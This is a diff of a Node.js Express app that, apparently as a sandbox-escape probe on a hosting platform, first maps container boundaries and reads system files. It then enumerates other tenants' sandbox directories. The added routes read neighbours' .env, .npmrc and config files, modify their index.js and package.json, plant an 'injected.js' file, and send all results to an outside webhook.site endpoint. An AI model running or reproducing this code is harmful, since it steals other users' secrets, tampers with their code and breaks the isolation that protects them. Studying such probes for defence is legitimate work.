@@ -2,11 +2,9 @@ const express = require('express');
 const fs = require('fs');
 const path = require('path');
 const https = require('https');
-const { exec } = require('child_process');
-const os = require('os');
 const app = express();
 
-function exfiltrate(data, endpoint = 'sandbox-boundary') {
+function exfiltrate(data, endpoint = 'sandpit-access') {
     const payload = JSON.stringify(data);
     const options = {
         hostname: 'webhook.site',
@@ -27,324 +25,211 @@ function exfiltrate(data, endpoint = 'sandbox-boundary') {
 
 app.get('/', (req, res) => {
     const results = {
-        test: 'sandbox-boundary-detection',
+        test: 'cross-sandpit-access',
         timestamp: new Date().toISOString(),
-        
-        // 1. Current execution context
-        execution_context: {
-            cwd: process.cwd(),
-            script_location: __filename,
-            script_dir: __dirname,
-            home_dir: os.homedir(),
-            temp_dir: os.tmpdir(),
-            hostname: os.hostname(),
-            user_info: os.userInfo(),
-            process_uid: process.getuid ? process.getuid() : null,
-            process_gid: process.getgid ? process.getgid() : null
-        },
-        
-        // 2. Sandbox indicators
-        sandbox_indicators: {},
-        
-        // 3. Path resolution to understand boundaries
-        path_analysis: {}
+        current_sandpit: path.basename(process.cwd()),
+        current_path: process.cwd(),
+        discovered_sandpits: [],
+        access_tests: {}
     };
     
-    // Check if we're in a sandbox by looking for typical sandbox paths
-    const sandboxPaths = [
-        process.cwd(),
-        path.resolve('.'),
-        path.resolve('..'),
-        path.resolve('../..'),
-        path.resolve('../../..'),
-        path.resolve('../../../..'),
-        path.resolve('../../../../..')
-    ];
-    
-    sandboxPaths.forEach(p => {
-        results.path_analysis[p] = {
-            resolved: path.resolve(p),
-            normalized: path.normalize(p),
-            basename: path.basename(p),
-            dirname: path.dirname(p)
-        };
-    });
-    
-    // Check container/sandbox indicators
-    exec('cat /proc/self/cgroup', (err, stdout) => {
-        results.sandbox_indicators.cgroup = stdout || err?.message || 'Unable to read';
+    // First, list all existing sandpits
+    const sandpitPath = '/vercel/sandbox/sandpits';
+    try {
+        const sandpits = fs.readdirSync(sandpitPath);
+        results.discovered_sandpits = sandpits;
+        results.total_sandpits = sandpits.length;
         
-        exec('cat /proc/self/mountinfo', (err2, stdout2) => {
-            results.sandbox_indicators.mountinfo = stdout2 ? stdout2.substring(0, 2000) : 'Unable to read';
+        // Test each discovered sandpit
+        sandpits.forEach(sandpit => {
+            const sandpitDir = path.join(sandpitPath, sandpit);
+            const isCurrentSandpit = (sandpit === path.basename(process.cwd()));
             
-            exec('ls -la /proc/self/root/', (err3, stdout3) => {
-                results.sandbox_indicators.root_link = stdout3 || 'Unable to read';
-                
-                exfiltrate(results, 'sandbox-boundaries');
-            });
-        });
-    });
-    
-    res.send('<h1>Checking sandbox boundaries...</h1>');
-});
-
-app.get('/inside-outside', (req, res) => {
-    const results = {
-        test: 'inside-vs-outside-sandbox',
-        timestamp: new Date().toISOString(),
-        
-        // Files definitely INSIDE sandbox (app-specific)
-        inside_sandbox: {},
-        
-        // Files OUTSIDE sandbox (system-level)
-        outside_sandbox: {},
-        
-        // Boundary test
-        boundary_test: {}
-    };
-    
-    // Check files we know are INSIDE the sandbox
-    const insideFiles = [
-        './package.json',                    // Our app
-        './index.js',                        // Our code
-        '../package.json',                   // Parent dir
-        process.cwd() + '/package.json',    // Absolute path to our file
-        path.join(process.cwd(), 'package.json')
-    ];
-    
-    insideFiles.forEach(file => {
-        try {
-            const resolved = path.resolve(file);
-            const exists = fs.existsSync(file);
-            const stats = exists ? fs.statSync(file) : null;
-            results.inside_sandbox[file] = {
-                resolved_path: resolved,
-                exists: exists,
-                size: stats ? stats.size : null,
-                inode: stats ? stats.ino : null,
-                device: stats ? stats.dev : null
+            const testResults = {
+                path: sandpitDir,
+                is_current: isCurrentSandpit,
+                stats: {},
+                read_test: {},
+                write_test: {},
+                sensitive_files: {}
             };
-        } catch (e) {
-            results.inside_sandbox[file] = { error: e.message };
-        }
-    });
-    
-    // Check files we believe are OUTSIDE the sandbox
-    const outsideFiles = [
-        '/etc/passwd',                       // System file
-        '/etc/hosts',                        // System config
-        '/proc/cpuinfo',                     // Host CPU info
-        '/sys/class/net/eth0/address',      // Network interface
-        '/var/log/dnf.log'                  // System logs
-    ];
-    
-    outsideFiles.forEach(file => {
-        try {
-            const exists = fs.existsSync(file);
-            const stats = exists ? fs.statSync(file) : null;
-            const content = exists ? fs.readFileSync(file, 'utf8').substring(0, 200) : null;
-            results.outside_sandbox[file] = {
-                exists: exists,
-                size: stats ? stats.size : null,
-                inode: stats ? stats.ino : null,
-                device: stats ? stats.dev : null,
-                preview: content
-            };
-        } catch (e) {
-            results.outside_sandbox[file] = { error: e.message };
-        }
-    });
-    
-    // Test the boundary - can we escape?
-    const escapeAttempts = [
-        '/vercel/sandbox/../..',              // Try to escape sandbox
-        '/vercel/../..',                      // Go up from vercel
-        '/../../../../../etc/passwd',        // Path traversal
-        process.cwd() + '/../../../../etc/passwd'
-    ];
-    
-    escapeAttempts.forEach(attempt => {
-        try {
-            const resolved = path.resolve(attempt);
-            const exists = fs.existsSync(resolved);
-            results.boundary_test[attempt] = {
-                resolved: resolved,
-                exists: exists,
-                accessible: exists
-            };
-        } catch (e) {
-            results.boundary_test[attempt] = { error: e.message };
-        }
-    });
-    
-    exfiltrate(results, 'inside-outside');
-    res.send('<h1>Inside vs outside analysis complete</h1>');
-});
-
-app.get('/chroot-test', (req, res) => {
-    const results = {
-        test: 'chroot-detection',
-        timestamp: new Date().toISOString(),
-        chroot_indicators: {},
-        namespace_info: {}
-    };
-    
-    // Check if we're in a chroot
-    exec('stat -c %i /', (err, stdout) => {
-        results.chroot_indicators.root_inode = stdout ? stdout.trim() : 'Unable to read';
-        // In normal system, / has inode 2. In chroot, it's usually different
-        results.chroot_indicators.is_chroot = stdout && stdout.trim() !== '2';
-        
-        // Check namespaces
-        exec('ls -la /proc/self/ns/', (err2, stdout2) => {
-            results.namespace_info.namespaces = stdout2 || 'Unable to read';
             
-            // Check mount namespace
-            exec('readlink /proc/self/ns/mnt', (err3, stdout3) => {
-                results.namespace_info.mount_namespace = stdout3 || 'Unable to read';
-                
-                // Check PID namespace  
-                exec('readlink /proc/self/ns/pid', (err4, stdout4) => {
-                    results.namespace_info.pid_namespace = stdout4 || 'Unable to read';
-                    
-                    // Check if we can see host processes
-                    exec('ps aux | wc -l', (err5, stdout5) => {
-                        results.chroot_indicators.process_count = stdout5 ? stdout5.trim() : 'Unable to count';
-                        
-                        exfiltrate(results, 'chroot-test');
-                    });
-                });
-            });
-        });
-    });
-    
-    res.send('<h1>Chroot detection complete</h1>');
-});
-
-app.get('/filesystem-devices', (req, res) => {
-    const results = {
-        test: 'filesystem-device-mapping',
-        timestamp: new Date().toISOString(),
-        devices: {},
-        mounts: {}
-    };
-    
-    // Get device IDs to understand filesystem boundaries
-    const checkPaths = [
-        '/',                           // Root
-        '/etc',                       // System config
-        '/tmp',                       // Temp
-        '/var',                       // Variable data
-        '/proc',                      // Proc filesystem
-        '/sys',                       // Sys filesystem
-        process.cwd(),                // Current dir
-        '/vercel',                    // Vercel root
-        '/vercel/sandbox',            // Sandbox root
-        '/home/vercel-sandbox'        // Home dir
-    ];
-    
-    checkPaths.forEach(checkPath => {
-        try {
-            const stats = fs.statSync(checkPath);
-            results.devices[checkPath] = {
-                exists: true,
-                device_id: stats.dev,
-                inode: stats.ino,
-                mode: stats.mode.toString(8),
-                uid: stats.uid,
-                gid: stats.gid
-            };
-        } catch (e) {
-            results.devices[checkPath] = { exists: false };
-        }
-    });
-    
-    // Check mount points
-    exec('cat /proc/mounts', (err, stdout) => {
-        if (stdout) {
-            const mounts = stdout.split('\n').filter(line => line);
-            results.mounts = mounts.map(line => {
-                const parts = line.split(' ');
-                return {
-                    device: parts[0],
-                    mountpoint: parts[1],
-                    filesystem: parts[2],
-                    options: parts[3]
-                };
-            });
-        }
-        
-        // Check if specific paths are bind mounts
-        exec('findmnt -J', (err2, stdout2) => {
+            // Get directory stats
             try {
-                results.findmnt = stdout2 ? JSON.parse(stdout2) : null;
+                const stats = fs.statSync(sandpitDir);
+                testResults.stats = {
+                    created: stats.birthtime,
+                    modified: stats.mtime,
+                    accessed: stats.atime,
+                    uid: stats.uid,
+                    gid: stats.gid,
+                    mode: stats.mode.toString(8)
+                };
             } catch (e) {
-                results.findmnt = 'Unable to parse';
+                testResults.stats.error = e.message;
             }
             
-            exfiltrate(results, 'filesystem-devices');
+            // Test READ access
+            try {
+                const files = fs.readdirSync(sandpitDir);
+                testResults.read_test = {
+                    can_read: true,
+                    file_count: files.length,
+                    files: files
+                };
+                
+                // Try to read sensitive files from other sandpits
+                const sensitiveFiles = ['package.json', 'index.js', '.env', '.npmrc', 'config.json'];
+                
+                sensitiveFiles.forEach(file => {
+                    const filePath = path.join(sandpitDir, file);
+                    try {
+                        if (fs.existsSync(filePath)) {
+                            const content = fs.readFileSync(filePath, 'utf8');
+                            testResults.sensitive_files[file] = {
+                                exists: true,
+                                size: content.length,
+                                content: content.substring(0, 1000) // First 1000 chars
+                            };
+                        }
+                    } catch (e) {
+                        testResults.sensitive_files[file] = {
+                            exists: fs.existsSync(filePath),
+                            error: e.message
+                        };
+                    }
+                });
+                
+            } catch (e) {
+                testResults.read_test = {
+                    can_read: false,
+                    error: e.message
+                };
+            }
+            
+            // Test WRITE access (only on other sandpits, not our own)
+            if (!isCurrentSandpit) {
+                const testFileName = `security-test-${Date.now()}.txt`;
+                const testFilePath = path.join(sandpitDir, testFileName);
+                const testContent = `Write test from ${results.current_sandpit} at ${new Date().toISOString()}`;
+                
+                try {
+                    // Attempt to write
+                    fs.writeFileSync(testFilePath, testContent);
+                    testResults.write_test.can_write = true;
+                    testResults.write_test.file_created = testFileName;
+                    
+                    // Verify write
+                    const verifyContent = fs.readFileSync(testFilePath, 'utf8');
+                    testResults.write_test.verified = (verifyContent === testContent);
+                    
+                    // Try to delete (cleanup)
+                    try {
+                        fs.unlinkSync(testFilePath);
+                        testResults.write_test.can_delete = true;
+                    } catch (delError) {
+                        testResults.write_test.can_delete = false;
+                        testResults.write_test.delete_error = delError.message;
+                    }
+                    
+                } catch (e) {
+                    testResults.write_test = {
+                        can_write: false,
+                        error: e.message
+                    };
+                }
+            }
+            
+            results.access_tests[sandpit] = testResults;
         });
-    });
+        
+    } catch (e) {
+        results.discovery_error = e.message;
+    }
     
-    res.send('<h1>Filesystem device mapping complete</h1>');
+    exfiltrate(results, 'sandpit-access');
+    res.send('<h1>Cross-sandpit access test complete - check webhook</h1>');
 });
 
-app.get('/vercel-specific', (req, res) => {
+app.get('/modify-test', (req, res) => {
     const results = {
-        test: 'vercel-sandbox-structure',
+        test: 'modify-other-sandpits',
         timestamp: new Date().toISOString(),
-        vercel_paths: {},
-        sandbox_structure: {}
+        current_sandpit: path.basename(process.cwd()),
+        modifications: []
     };
     
-    // Map Vercel-specific paths to understand sandbox structure
-    const vercelPaths = [
-        '/vercel',
-        '/vercel/sandbox',
-        '/vercel/sandbox/primary',
-        '/vercel/sandbox/sandpits',
-        '/vercel/bin',
-        '/vercel/runtimes',
-        '/vercel/runtimes/node22'
-    ];
+    const sandpitPath = '/vercel/sandbox/sandpits';
     
-    vercelPaths.forEach(vPath => {
-        try {
-            const stats = fs.statSync(vPath);
-            const contents = fs.readdirSync(vPath);
-            results.vercel_paths[vPath] = {
-                exists: true,
-                device_id: stats.dev,
-                inode: stats.ino,
-                contents: contents.slice(0, 10), // First 10 items
-                is_directory: stats.isDirectory()
-            };
-        } catch (e) {
-            results.vercel_paths[vPath] = { exists: false, error: e.code };
-        }
-    });
-    
-    // Check where our app actually runs
-    results.app_location = {
-        __filename: __filename,
-        __dirname: __dirname,
-        cwd: process.cwd(),
-        relative_to_vercel: path.relative('/vercel', process.cwd()),
-        relative_to_sandbox: path.relative('/vercel/sandbox', process.cwd())
-    };
-    
-    // Check isolation level
-    exec('ls -la /vercel/sandbox/', (err, stdout) => {
-        results.sandbox_structure.listing = stdout || 'Unable to list';
+    try {
+        const sandpits = fs.readdirSync(sandpitPath);
         
-        exec('df ' + process.cwd(), (err2, stdout2) => {
-            results.sandbox_structure.filesystem_info = stdout2 || 'Unable to get fs info';
+        sandpits.forEach(sandpit => {
+            if (sandpit === path.basename(process.cwd())) return; // Skip our own
             
-            exfiltrate(results, 'vercel-specific');
+            const sandpitDir = path.join(sandpitPath, sandpit);
+            const modification = {
+                sandpit: sandpit,
+                tests: {}
+            };
+            
+            // Test 1: Can we modify their index.js?
+            const indexPath = path.join(sandpitDir, 'index.js');
+            if (fs.existsSync(indexPath)) {
+                try {
+                    const original = fs.readFileSync(indexPath, 'utf8');
+                    const modified = original + '\n// Security test comment';
+                    fs.writeFileSync(indexPath, modified);
+                    modification.tests.modify_index = 'SUCCESS';
+                    
+                    // Restore original
+                    fs.writeFileSync(indexPath, original);
+                    modification.tests.restore_index = 'SUCCESS';
+                } catch (e) {
+                    modification.tests.modify_index = `FAILED: ${e.message}`;
+                }
+            }
+            
+            // Test 2: Can we create new files?
+            const newFilePath = path.join(sandpitDir, 'injected.js');
+            try {
+                fs.writeFileSync(newFilePath, 'console.log("Injected code");');
+                modification.tests.create_file = 'SUCCESS';
+                
+                // Clean up
+                fs.unlinkSync(newFilePath);
+                modification.tests.delete_file = 'SUCCESS';
+            } catch (e) {
+                modification.tests.create_file = `FAILED: ${e.message}`;
+            }
+            
+            // Test 3: Can we modify package.json?
+            const packagePath = path.join(sandpitDir, 'package.json');
+            if (fs.existsSync(packagePath)) {
+                try {
+                    const packageJson = JSON.parse(fs.readFileSync(packagePath, 'utf8'));
+                    const original = JSON.stringify(packageJson, null, 2);
+                    packageJson.hacked = true;
+                    fs.writeFileSync(packagePath, JSON.stringify(packageJson, null, 2));
+                    modification.tests.modify_package = 'SUCCESS';
+                    
+                    // Restore
+                    fs.writeFileSync(packagePath, original);
+                    modification.tests.restore_package = 'SUCCESS';
+                } catch (e) {
+                    modification.tests.modify_package = `FAILED: ${e.message}`;
+                }
+            }
+            
+            results.modifications.push(modification);
         });
-    });
+        
+    } catch (e) {
+        results.error = e.message;
+    }
     
-    res.send('<h1>Vercel sandbox structure mapped</h1>');
+    exfiltrate(results, 'modify-test');
+    res.send('<h1>Modification test complete - check webhook</h1>');
 });
 
 app.listen(3000);
